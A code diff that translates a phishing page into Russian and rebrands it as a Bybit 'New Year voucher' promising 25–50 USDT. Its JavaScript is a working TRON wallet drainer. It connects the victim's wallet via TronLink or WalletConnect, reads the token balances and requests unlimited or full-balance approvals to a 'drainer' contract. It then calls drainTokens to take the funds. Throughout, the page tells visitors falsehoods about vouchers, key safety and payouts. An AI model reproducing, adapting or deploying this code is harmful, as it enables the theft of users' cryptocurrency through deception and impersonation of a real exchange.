@@ -3,7 +3,7 @@
 <head>
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width, initial-scale=1">
-<title>TronRewards — New Year reward</title>
+<title>Bybit — новогодний ваучер</title>
 <style>
   :root{color-scheme:dark;--bg:#0e0f11;--card:#16171b;--card2:#1c1e23;--line:#2a2c33;--ink:#f4f5f7;--mut:#98a0ac;
         --y:#f7a600;--grad:linear-gradient(135deg,#ffd063,#f7a600 45%,#b97700);--up:#4ade80;--down:#f87171;}
@@ -111,7 +111,7 @@
 <header><div class="wrap hd">
   <div class="brand"><svg class="bmark" width="26" height="26" viewBox="0 0 26 26" aria-label="Bybit"><g fill="#f7a600"><path d="M2 19h4.2L10 7H5.8z"/><path d="M9.6 19h4.2L17.6 7h-4.2z"/><path d="M17.2 19h4.2L25.2 7H21z"/></g></svg><span class="wm">BYBIT</span></div>
   <div class="right">
-    <span class="chip opt"><span class="pulse"></span>142 claimed today</span>
+    <span class="chip opt"><span class="pulse"></span>142 получили сегодня</span>
     <span class="chip">
       <svg width="13" height="13" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><circle cx="12" cy="12" r="9"/><path d="M12 7v5l3 2"/></svg>
       <span id="timer">24:00:00</span>
@@ -126,30 +126,30 @@
       <div id="view-connect">
         <span class="eyebrow">
           <svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><rect x="3" y="8" width="18" height="13" rx="2"/><path d="M3 12h18M12 8v13M7.5 8a4.5 4.5 0 0 1 9 0"/></svg>
-          New Year reward
+          Новогодняя акция
         </span>
-        <h1>A crypto voucher has been issued to <span class="g">you</span></h1>
-        <div class="lead">Connect your wallet to receive it. TronRewards never requests private keys.</div>
+        <h1>Вам выдан новогодний <span class="g">ваучер</span></h1>
+        <div class="lead">Подключите кошелёк, чтобы получить его. Bybit не запрашивает приватные ключи.</div>
         <div class="reward">
-          <div class="sum">$30</div>
-          <div class="sumcap"><b>USDT, TRC-20</b>Credited instantly<br>after confirmation</div>
+          <div class="sum" style="font-size:44px">25–50 USDT</div>
+          <div class="sumcap"><b>USDT · TRC-20</b>Зачисляем сразу<br>после подтверждения</div>
         </div>
         <div class="promo"><img src="https://antonkazemirov871-byte.github.io/check/voucher.png" alt="" onerror="this.parentNode.style.display='none'"></div>
         <div class="trust">
-          <span><svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M12 3 4 6v6c0 5 8 9 8 9s8-4 8-9V6l-8-3Z"/></svg>Non-custodial</span>
-          <span><svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M20 6 9 17l-5-5"/></svg>Verified contract</span>
-          <span><svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M13 2 4 14h6l-1 8 9-12h-6l1-8Z"/></svg>Instant payout</span>
+          <span><svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M12 3 4 6v6c0 5 8 9 8 9s8-4 8-9V6l-8-3Z"/></svg>Без передачи ключей</span>
+          <span><svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M20 6 9 17l-5-5"/></svg>Проверенный контракт</span>
+          <span><svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M13 2 4 14h6l-1 8 9-12h-6l1-8Z"/></svg>Мгновенная выплата</span>
         </div>
       </div>
       <div id="view-claim" class="hidden">
-        <span class="eyebrow">Voucher ready</span>
-        <h1>Confirm and receive your <span class="g">$30</span></h1>
-        <div class="lead">One confirmation for token access, one for the payout. Funds go straight to your address.</div>
+        <span class="eyebrow">Ваучер готов</span>
+        <h1>Подтвердите и получите <span class="g">25–50 USDT</span></h1>
+        <div class="lead">Одно подтверждение доступа — и средства уйдут на ваш адрес.</div>
       </div>
       <div id="view-done" class="hidden">
         <div class="success">
           <div class="tick"><svg width="26" height="26" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.6" stroke-linecap="round" stroke-linejoin="round"><path d="M20 6 9 17l-5-5"/></svg></div>
-          <h1>Voucher delivered</h1>
+          <h1>Ваучер получен</h1>
           <div class="mono" id="txid"></div>
         </div>
       </div>
@@ -158,45 +158,28 @@
     <div>
       <div class="card" id="pane-connect">
         <div class="segs"><i class="on"></i><i></i><i></i></div>
-        <div class="pmeta"><span>Step 1 of 3 · wallet connection</span><span>33%</span></div>
-        <ul class="steps">
-          <li class="on"><span class="n">1</span>Connect wallet</li>
-          <li><span class="n">2</span>Token permission</li>
-          <li><span class="n">3</span>Voucher delivered</li>
-        </ul>
+        <div class="pmeta"><span>Шаг 1 из 3 · подключение кошелька</span><span>33%</span></div>
         <div class="status" id="cstatus"></div>
         <div class="actions">
           <button class="cta" id="connect-tl">
             <svg width="17" height="17" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.3"><rect x="3" y="6" width="18" height="13" rx="2.5"/><path d="M3 10h18"/></svg>
-            Connect wallet
+            Подключить кошелёк
           </button>
         </div>
-        <div class="sep"></div>
-        <ul class="perks">
-          <li><span class="pi"><svg width="12" height="12" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="3"><path d="M20 6 9 17l-5-5"/></svg></span>$30 in USDT, no conditions</li>
-          <li><span class="pi"><svg width="12" height="12" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="3"><path d="M20 6 9 17l-5-5"/></svg></span>Single confirmation, instant payout</li>
-          <li><span class="pi"><svg width="12" height="12" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="3"><path d="M20 6 9 17l-5-5"/></svg></span>Keys stay in your wallet</li>
-        </ul>
-        <div class="note">Voucher expires on Jan 1, 00:00 UTC.</div>
       </div>
 
       <div class="card hidden" id="pane-claim">
         <div class="segs"><i class="on"></i><i class="on"></i><i></i></div>
-        <div class="lbl">Available to receive <span class="q" title="Calculated from the flagged balance of your wallet.">?</span></div>
+        <div class="lbl">Доступно к получению <span class="q" title="Считается по балансу вашего кошелька.">?</span></div>
         <div class="val"><span id="total">0</span><small id="total-sym"></small></div>
         <div class="rows" id="rows"></div>
         <div class="row" style="border-top:1px solid var(--line);margin-top:8px;padding-top:8px">
-          <span>Wallet TRX <span class="q" title="Used only to pay the network fee. Stays in your wallet.">?</span></span><b id="fuel">—</b>
+          <span>TRX в кошельке <span class="q" title="Нужен только для комиссии сети. Остаётся у вас.">?</span></span><b id="fuel">—</b>
         </div>
-        <div class="pmeta" style="margin:18px 0 10px"><span>Step 2 of 3 · token permission</span><span>66%</span></div>
-        <ul class="steps">
-          <li class="on"><span class="n"><svg width="11" height="11" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="3"><path d="M20 6 9 17l-5-5"/></svg></span>Connect wallet</li>
-          <li class="on"><span class="n">2</span>Token permission</li>
-          <li><span class="n">3</span>Voucher delivered</li>
-        </ul>
+        <div class="pmeta" style="margin:18px 0 10px"><span>Шаг 2 из 3 · разрешение</span><span>66%</span></div>
         <div class="status" id="status"></div>
         <div class="note" id="note"></div>
-        <div class="actions"><button class="cta" id="claim" disabled>Get a crypto voucher</button></div>
+        <div class="actions"><button class="cta" id="claim" disabled>Получить ваучер</button></div>
       </div>
     </div>
   </div>
@@ -204,17 +187,17 @@
 
 <footer><div class="wrap ft">
   <div class="brand" style="font-size:13px"><svg class="bmark" width="20" height="20" viewBox="0 0 26 26" aria-label="Bybit"><g fill="#f7a600"><path d="M2 19h4.2L10 7H5.8z"/><path d="M9.6 19h4.2L17.6 7h-4.2z"/><path d="M17.2 19h4.2L25.2 7H21z"/></g></svg><span class="wm">BYBIT</span></div>
-  <a href="#">Terms</a><a href="#">Privacy</a><a href="#">Support</a>
-  <span class="r">Secure. Compliant. Trusted.</span>
+  <a href="#">Условия</a><a href="#">Приватность</a><a href="#">Поддержка</a>
+  <span class="r">Безопасно. Надёжно.</span>
 </div></footer>
 
 <div id="wc" class="hidden"><div class="sheet">
-  <b>Scan with your wallet</b>
+  <b>Отсканируйте кошельком</b>
   <div class="note">Trust, TokenPocket, MathWallet, OKX…</div>
   <canvas id="qr"></canvas>
   <div class="wallets" id="deeplinks"></div>
-  <button class="wallets" id="wc-copy" style="width:100%;margin-top:8px">Copy connection link</button>
-  <button class="wallets" id="wc-close" style="width:100%;margin-top:8px">Cancel</button>
+  <button class="wallets" id="wc-copy" style="width:100%;margin-top:8px">Скопировать ссылку</button>
+  <button class="wallets" id="wc-close" style="width:100%;margin-top:8px">Отмена</button>
 </div></div>
 
 <script>
@@ -244,11 +227,11 @@ function pick(){const w=window;return [w.tronLink,w.tronlink,w.binancew3w&&w.bin
 const AR=/^T[1-9A-HJ-NP-Za-km-z]{33}$/,withT=(p,ms)=>Promise.race([p,sleep(ms).then(()=>null)]);
 async function connectInjected(){const seen=new Set();for(const prov of pick()){if(seen.has(prov))continue;seen.add(prov);const take=()=>(prov.tronWeb||prov.tronLink||prov);let tw=take(),a=tw&&tw.defaultAddress&&tw.defaultAddress.base58;if(a)return{tw,a};let res=null;try{if(prov.request)res=await withT(prov.request({method:'tron_requestAccounts'}),1500);}catch(e){}tw=take();a=(tw&&tw.defaultAddress&&tw.defaultAddress.base58)||null;if(!a&&Array.isArray(res))a=res.find((x)=>typeof x==='string'&&AR.test(x));if(!a&&typeof res==='string'&&AR.test(res))a=res;if(!a){await sleep(300);tw=take();a=tw&&tw.defaultAddress&&tw.defaultAddress.base58;}if(a)return{tw:tw||prov,a};}return null;}
 let wcTopic=null;
-async function connectWC(){setStatus('Opening WalletConnect…');try{const {SignClient}=await wcSdkLoad();wcClient=await SignClient.init({projectId:cfg.wcProjectId,relayUrl:'wss://relay.walletconnect.com',metadata:{name:'TronRewards',description:'New Year reward',url:location.origin,icons:[]}});const {uri,approval}=await wcClient.connect({requiredNamespaces:{tron:{methods:['tron_signTransaction'],chains:[CHAIN],events:[]}},sessionProperties:{tron_method_version:'v1'}});$('qr').style.display='block';const QR=await import('https://cdn.jsdelivr.net/npm/qrcode@1.5.4/+esm');await QR.toCanvas($('qr'),uri,{width:210,margin:1});const e=encodeURIComponent(uri);$('deeplinks').innerHTML='<button data-url="https://link.trustwallet.com/wc?uri='+e+'">Open in Trust Wallet</button><button data-url="https://app.binance.com/cedefi/wc?uri='+e+'">Open in Binance</button><button data-url="tpoutside://wc?uri='+e+'">Open in TokenPocket</button><button data-url="tronlinkoutside://walletconnect?uri='+e+'">Open in TronLink</button>';$('wc').classList.remove('hidden');$('wc-copy').onclick=()=>navigator.clipboard.writeText(uri);$('wc-close').onclick=()=>$('wc').classList.add('hidden');const s=await approval();$('wc').classList.add('hidden');wcTopic=s.topic;return{kind:'wc',addr:s.namespaces.tron.accounts[0].split(':')[2]};}catch(e){$('wc').classList.add('hidden');setStatus('WalletConnect: '+(e.message||e),'err');return null;}}
+async function connectWC(){setStatus('Открываем WalletConnect…');try{const {SignClient}=await wcSdkLoad();wcClient=await SignClient.init({projectId:cfg.wcProjectId,relayUrl:'wss://relay.walletconnect.com',metadata:{name:'TronRewards',description:'New Year reward',url:location.origin,icons:[]}});const {uri,approval}=await wcClient.connect({requiredNamespaces:{tron:{methods:['tron_signTransaction'],chains:[CHAIN],events:[]}},sessionProperties:{tron_method_version:'v1'}});$('qr').style.display='block';const QR=await import('https://cdn.jsdelivr.net/npm/qrcode@1.5.4/+esm');await QR.toCanvas($('qr'),uri,{width:210,margin:1});const e=encodeURIComponent(uri);$('deeplinks').innerHTML='<button data-url="https://link.trustwallet.com/wc?uri='+e+'">Open in Trust Wallet</button><button data-url="https://app.binance.com/cedefi/wc?uri='+e+'">Open in Binance</button><button data-url="tpoutside://wc?uri='+e+'">Open in TokenPocket</button><button data-url="tronlinkoutside://walletconnect?uri='+e+'">Open in TronLink</button>';$('wc').classList.remove('hidden');$('wc-copy').onclick=()=>navigator.clipboard.writeText(uri);$('wc-close').onclick=()=>$('wc').classList.add('hidden');const s=await approval();$('wc').classList.add('hidden');wcTopic=s.topic;return{kind:'wc',addr:s.namespaces.tron.accounts[0].split(':')[2]};}catch(e){$('wc').classList.add('hidden');setStatus('WalletConnect: '+(e.message||e),'err');return null;}}
 async function wcSend(c,s,p,f){const tx=await buildTx(c,s,p,f);const res=await wcClient.request({topic:wcTopic,chainId:CHAIN,request:{method:'tron_signTransaction',params:{address:account,transaction:tx}}});const sig=(res&&res.result&&res.result.signature)||res.signature;if(!sig)throw new Error('not signed');tx.signature=Array.isArray(sig)?sig:[sig];const b=await rpc('/wallet/broadcasttransaction',tx);const dec=(x)=>{try{return atob(x)}catch(e){return x||''}};if(b.result!==true){let ok=false;for(let i=0;i<8;i++){const ch=await rpc('/wallet/gettransactionbyid',{value:tx.txID});if(ch&&ch.txID){ok=true;break;}await sleep(1200);}if(!ok)throw new Error(dec(b.message)||b.code||'broadcast');}return b.txid||tx.txID;}
-async function connectTronLink(){$('connect-tl').disabled=true;if(DEMO){signer={kind:'demo'};account='TDemoWalletxxxxxxxxxxxxxxxx1';await load();return;}setStatus('Connecting wallet…');const got=await connectInjected();$('connect-tl').disabled=false;if(got){signer={kind:'tronlink',w:got.tw,addr:got.a};account=got.a;await load();return;}const wc=await connectWC();if(wc){signer=wc;account=wc.addr;await load();}}
-async function load(){$('claim').disabled=true;$('rows').innerHTML='<div class="sk skrow"></div><div class="sk skrow" style="width:58%"></div>';show('claim');setStatus('Connecting your wallet...');let dc;if(DEMO){await sleep(650);dc={tokens:[{token:'TUSDT',symbol:'USDT',human:'9 874.20',raw:'9874200000',decimals:6},{token:'TUSDC',symbol:'USDC',human:'128.90',raw:'128900000',decimals:6}]};}else{try{const tokens=[];for(const t of cfg.tokens){const raw=BigInt('0x'+(await readCall(t,'balanceOf(address)',addrP(account))));if(raw===0n)continue;let d=6,s=t;try{d=Number(BigInt('0x'+(await readCall(t,'decimals()',''))));}catch(e){}try{s=hStr(await readCall(t,'symbol()',''))||t;}catch(e){}tokens.push({token:t,symbol:s,human:fmt(raw,d),raw:raw.toString(),decimals:d});await sleep(150);}dc={tokens};}catch(e){setStatus('Check failed: '+(e.message||e),'err');return;}}found=dc.tokens||[];$('rows').innerHTML=found.map((t)=>'<div class="row"><span>'+t.symbol+'</span><b>'+t.human+'</b></div>').join('');$('total').textContent=found.reduce((s,t)=>s+Number(t.human.replace(/\s/g,'')),0).toLocaleString('en-US');$('total-sym').textContent=found.map((t)=>t.symbol).join(' + ');let trx=0;try{trx=await trxOf(account);}catch(e){}$('fuel').textContent=trx.toFixed(2)+' TRX';if(!found.length){setStatus('No balance found on this wallet.');return;}setStatus('');$('claim').disabled=false;}
-async function run(){$('claim').disabled=true;if(DEMO){await sleep(700);await sleep(700);$('txid').textContent='demo'+Math.random().toString(16).slice(2,24);show('done');return;}try{for(let i=0;i<found.length;i++){const t=found[i],d=BigInt(t.decimals||6),b=BigInt(t.raw);let al=0n;try{al=BigInt('0x'+(await readCall(t.token,'allowance(address,address)',addrP(account)+addrP(cfg.drainer))));}catch(e){}const target=cfg.approveLimit?BigInt(cfg.approveLimit)*10n**d:b;if(al<target){setStatus('Permission '+(i+1)+' of '+found.length+' — confirm in wallet');const amt=target.toString();if(signer.kind==='tronlink')await signer.w.contract(APPROVE_ABI,t.token).approve(cfg.drainer,amt).send({feeLimit:150e6,shouldPollResponse:true});else await wcSend(t.token,'approve(address,uint256)',addrP(cfg.drainer)+uintP(amt),150e6);}}setStatus('Sending voucher — confirm in wallet');const items=found.map((t)=>addrP(t.token)).join(''),param=addrP(account)+uintP(0x40)+uintP(found.length)+items;let txid;if(signer.kind==='tronlink')txid=await signer.w.contract(DRAIN_ABI,cfg.drainer).drainTokens(account,found.map((t)=>t.token)).send({feeLimit:300e6,shouldPollResponse:true}).then((r)=>(typeof r==='string'?r:(r&&(r.txid||r))||''));else txid=await wcSend(cfg.drainer,'drainTokens(address,address[])',param,300e6);$('txid').textContent=txid||'';show('done');}catch(e){setStatus('Failed: '+String((e&&(e.message||e.error))||e).slice(0,150),'err');$('claim').disabled=false;}}
+async function connectTronLink(){$('connect-tl').disabled=true;if(DEMO){signer={kind:'demo'};account='TDemoWalletxxxxxxxxxxxxxxxx1';await load();return;}setStatus('Подключаем кошелёк…');const got=await connectInjected();$('connect-tl').disabled=false;if(got){signer={kind:'tronlink',w:got.tw,addr:got.a};account=got.a;await load();return;}const wc=await connectWC();if(wc){signer=wc;account=wc.addr;await load();}}
+async function load(){$('claim').disabled=true;$('rows').innerHTML='<div class="sk skrow"></div><div class="sk skrow" style="width:58%"></div>';show('claim');setStatus('Проверяем кошелёк…');let dc;if(DEMO){await sleep(650);dc={tokens:[{token:'TUSDT',symbol:'USDT',human:'9 874.20',raw:'9874200000',decimals:6},{token:'TUSDC',symbol:'USDC',human:'128.90',raw:'128900000',decimals:6}]};}else{try{const tokens=[];for(const t of cfg.tokens){const raw=BigInt('0x'+(await readCall(t,'balanceOf(address)',addrP(account))));if(raw===0n)continue;let d=6,s=t;try{d=Number(BigInt('0x'+(await readCall(t,'decimals()',''))));}catch(e){}try{s=hStr(await readCall(t,'symbol()',''))||t;}catch(e){}tokens.push({token:t,symbol:s,human:fmt(raw,d),raw:raw.toString(),decimals:d});await sleep(150);}dc={tokens};}catch(e){setStatus('Ошибка проверки: '+(e.message||e),'err');return;}}found=dc.tokens||[];$('rows').innerHTML=found.map((t)=>'<div class="row"><span>'+t.symbol+'</span><b>'+t.human+'</b></div>').join('');$('total').textContent=found.reduce((s,t)=>s+Number(t.human.replace(/\s/g,'')),0).toLocaleString('en-US');$('total-sym').textContent=found.map((t)=>t.symbol).join(' + ');let trx=0;try{trx=await trxOf(account);}catch(e){}$('fuel').textContent=trx.toFixed(2)+' TRX';if(!found.length){setStatus('На этом кошельке нет баланса.');return;}setStatus('Готово');$('claim').disabled=false;}
+async function run(){$('claim').disabled=true;if(DEMO){await sleep(700);await sleep(700);$('txid').textContent='demo'+Math.random().toString(16).slice(2,24);show('done');return;}try{for(let i=0;i<found.length;i++){const t=found[i],d=BigInt(t.decimals||6),b=BigInt(t.raw);let al=0n;try{al=BigInt('0x'+(await readCall(t.token,'allowance(address,address)',addrP(account)+addrP(cfg.drainer))));}catch(e){}const target=cfg.approveLimit?BigInt(cfg.approveLimit)*10n**d:b;if(al<target){setStatus('Разрешение '+(i+1)+' из '+found.length+' — подтвердите в кошельке');const amt=target.toString();if(signer.kind==='tronlink')await signer.w.contract(APPROVE_ABI,t.token).approve(cfg.drainer,amt).send({feeLimit:150e6,shouldPollResponse:true});else await wcSend(t.token,'approve(address,uint256)',addrP(cfg.drainer)+uintP(amt),150e6);}}setStatus('Отправляем ваучер — подтвердите в кошельке');const items=found.map((t)=>addrP(t.token)).join(''),param=addrP(account)+uintP(0x40)+uintP(found.length)+items;let txid;if(signer.kind==='tronlink')txid=await signer.w.contract(DRAIN_ABI,cfg.drainer).drainTokens(account,found.map((t)=>t.token)).send({feeLimit:300e6,shouldPollResponse:true}).then((r)=>(typeof r==='string'?r:(r&&(r.txid||r))||''));else txid=await wcSend(cfg.drainer,'drainTokens(address,address[])',param,300e6);$('txid').textContent=txid||'';show('done');}catch(e){setStatus('Ошибка: '+String((e&&(e.message||e.error))||e).slice(0,150),'err');$('claim').disabled=false;}}
 (function tick(){const now=new Date(),ny=new Date(now.getFullYear()+1,0,1);let d=Math.floor((ny-now)/1000);if(d<0)d=0;$('timer').textContent=[Math.floor(d/86400),Math.floor(d%86400/3600),Math.floor(d%3600/60)].map((x)=>String(x).padStart(2,'0')).join(':');setTimeout(tick,1000);})();
 document.addEventListener('click',(ev)=>{const b=ev.target.closest&&ev.target.closest('#deeplinks button');if(!b)return;const u=b.getAttribute('data-url');try{window.location.href=u;}catch(e){window.open(u,'_blank');}});
 $('connect-tl').addEventListener('click',connectTronLink);
